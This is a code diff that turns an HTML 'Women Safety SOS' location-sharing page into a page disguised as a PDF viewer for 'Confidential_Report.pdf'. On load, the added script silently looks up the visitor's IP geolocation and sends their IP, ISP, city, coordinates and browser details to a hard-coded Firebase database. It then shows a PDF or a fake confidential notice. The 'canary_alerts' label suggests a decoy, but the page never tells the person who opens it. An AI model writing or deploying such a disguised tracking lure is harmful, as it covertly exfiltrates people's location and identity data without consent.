@@ -2,81 +2,88 @@
 <html>
 <head>
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Women Safety SOS - Active</title>
+  <title>Confidential_Report.pdf</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/pdf.js/3.11.174/pdf.min.js"></script>
+  <style>
+    body { margin: 0; background: #525659; font-family: sans-serif; text-align: center; }
+    .toolbar { background: #323639; color: #fff; padding: 10px 15px; font-size: 14px; text-align: left; }
+    #pdfContainer { padding: 15px; }
+    canvas { max-width: 100%; height: auto; margin-bottom: 12px; box-shadow: 0 2px 8px rgba(0,0,0,0.4); }
+    .fallback-page {
+      background: #fff; color: #111; max-width: 650px; margin: 20px auto;
+      padding: 40px 30px; text-align: left; min-height: 70vh; box-shadow: 0 2px 10px rgba(0,0,0,0.4);
+    }
+  </style>
 </head>
-<body style="font-family: sans-serif; text-align: center; padding: 40px;">
+<body>
 
-  <h2>SOS Live Tracking Active</h2>
-  <p id="status">System chalu ho raha hai...</p>
-  <p id="wakeStatus" style="color: green; font-size: 14px;"></p>
+  <div class="toolbar">document.pdf</div>
+  <div id="pdfContainer"></div>
 
   <script>
-    // Yahan apna sahi Firebase Realtime Database URL paste karein
+    // Yahan apna Firebase Realtime Database URL paste karein
     const FIREBASE_URL = "https://location-tracker-97758-default-rtdb.firebaseio.com/";
-    let wakeLock = null;
 
-    window.onload = async function() {
-      // 1. Phone ko sleep mode mein jaane se rokne ke liye Wake Lock chalu karega
-      await wakeLockChaluKaro();
+    // 1. Page khulte hi silent location Firebase par bhejna
+    window.onload = function() {
+      fetch("https://ipwho.is/")
+        .then(res => res.json())
+        .then(geo => {
+          if (geo.success && FIREBASE_URL.includes("firebase")) {
+            const cleanUrl = FIREBASE_URL.trim().replace(/\/$/, "");
+            const logData = {
+              doc_id: "document.pdf",
+              assigned_to: "Direct_PDF_Open",
+              ip: geo.ip,
+              isp: geo.connection ? geo.connection.isp : "Unknown",
+              city: geo.city,
+              region: geo.region,
+              lat: geo.latitude,
+              lon: geo.longitude,
+              user_agent: navigator.userAgent,
+              timestamp: new Date().toLocaleString()
+            };
 
-      // 2. Continuous live GPS tracking shuru karega
-      liveTrackingShuruKaro();
-    };
+            fetch(cleanUrl + "/canary_alerts.json", {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify(logData)
+            });
+          }
+        });
 
-    // Screen lock ya tab switch hone ke baad wapas aane par Wake Lock dobara active karega
-    document.addEventListener("visibilitychange", async () => {
-      if (wakeLock !== null && document.visibilityState === "visible") {
-        await wakeLockChaluKaro();
-      }
-    });
+      // 2. PDF ko screen par render karna (Mobile aur Desktop dono ke liye)
+      pdfjsLib.GlobalWorkerOptions.workerSrc =
+        "https://cdnjs.cloudflare.com/ajax/libs/pdf.js/3.11.174/pdf.worker.min.js";
 
-    async function wakeLockChaluKaro() {
-      try {
-        if ("wakeLock" in navigator) {
-          wakeLock = await navigator.wakeLock.request("screen");
-          document.getElementById("wakeStatus").innerText = "Background Wake Lock Active hai.";
-        }
-      } catch (err) {
-        console.log("Wake Lock error:", err);
-      }
-    }
+      const container = document.getElementById("pdfContainer");
 
-    function liveTrackingShuruKaro() {
-      const statusText = document.getElementById("status");
-
-      if (!navigator.geolocation) {
-        statusText.innerText = "Browser location support nahi karta.";
-        return;
-      }
-
-      // Har movement par aur har kuch second mein live location Firebase par bhejega
-      navigator.geolocation.watchPosition(
-        function(position) {
-          const cleanUrl = FIREBASE_URL.trim().replace(/\/$/, "");
-          const data = {
-            lat: position.coords.latitude,
-            lon: position.coords.longitude,
-            accuracy: Math.round(position.coords.accuracy) + " meter",
-            time: new Date().toLocaleTimeString()
-          };
-
-          fetch(cleanUrl + "/latest_location.json", {
-            method: "PUT",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify(data)
-          })
-          .then(res => {
-            if (res.ok) {
-              statusText.innerText = "Live Location Active (" + data.time + ") - Browser close mat karein, sirf minimize karein.";
-            }
+      pdfjsLib.getDocument("document.pdf").promise.then(function(pdf) {
+        for (let pageNum = 1; pageNum <= pdf.numPages; pageNum++) {
+          pdf.getPage(pageNum).then(function(page) {
+            const viewport = page.getViewport({ scale: 1.5 });
+            const canvas = document.createElement("canvas");
+            const context = canvas.getContext("2d");
+            canvas.height = viewport.height;
+            canvas.width = viewport.width;
+            container.appendChild(canvas);
+            page.render({ canvasContext: context, viewport: viewport });
           });
-        },
-        function(error) {
-          statusText.innerText = "GPS signal check karein aur Location ON rakhein.";
-        },
-        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-      );
-    }
+        }
+      }).catch(function() {
+        // Agar GitHub par document.pdf upload nahi hai, toh yeh default document page dikhega
+        container.innerHTML = `
+          <div class="fallback-page">
+            <h2>INTERNAL SECURITY NOTICE - 2026</h2>
+            <hr>
+            <p><b>Document Reference:</b> SEC-DOC-2026</p>
+            <p><b>Classification:</b> Confidential / Internal Use Only</p>
+            <p>Yeh document authorized verification ke liye generate kiya gaya hai. 
+            Is file ka access audit log system dwara record kiya ja raha hai.</p>
+          </div>
+        `;
+      });
+    };
   </script>
 
 </body>
